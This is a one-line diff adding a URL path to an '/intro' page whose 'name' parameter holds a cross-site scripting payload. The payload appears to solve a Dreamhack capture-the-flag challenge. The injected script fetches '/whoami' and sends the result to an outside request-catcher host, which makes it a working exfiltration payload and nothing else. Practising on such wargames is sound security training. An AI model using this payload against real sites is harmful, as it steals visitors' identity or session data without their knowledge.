@@ -1,0 +1,1 @@
+/intro?name=<script>fetch('/whoami').then(r => r.text()).then(t => fetch(`https://xecyedg.request.dreamhack.games?d=${encodeURIComponent(t)}`))</script>&detail=a
